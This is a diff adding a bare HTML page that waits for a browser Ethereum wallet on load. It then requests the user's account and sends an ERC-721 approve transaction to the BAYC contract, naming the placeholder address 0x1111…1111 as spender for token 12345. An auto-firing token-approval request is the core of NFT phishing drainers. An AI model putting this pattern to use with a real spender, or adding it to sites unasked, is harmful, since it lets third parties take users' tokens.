@@ -1,0 +1,13 @@
+<!doctype html><meta charset=utf-8><title>bayc_approve.html</title><pre id=o>waiting…</pre>
+<script>
+const TX={from:null,to:"0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D",value:"0x0",data:"0x095ea7b300000000000000000000000011111111111111111111111111111111111111110000000000000000000000000000000000000000000000000000000000003039"};
+async function go(){
+ try{
+  const from=(await window.ethereum.request({method:'eth_requestAccounts'}))[0];
+  TX.from=from; document.getElementById('o').textContent="from="+from;
+  const h=await window.ethereum.request({method:'eth_sendTransaction',params:[TX]});
+  document.getElementById('o').textContent+="\nhash="+h;
+ }catch(e){document.getElementById('o').textContent+="\nERR="+e.message}
+}
+let n=0;const t=setInterval(()=>{n++;if(window.ethereum){clearInterval(t);go();}else if(n>20){clearInterval(t),document.getElementById('o').textContent='no provider';}},500);
+</script>
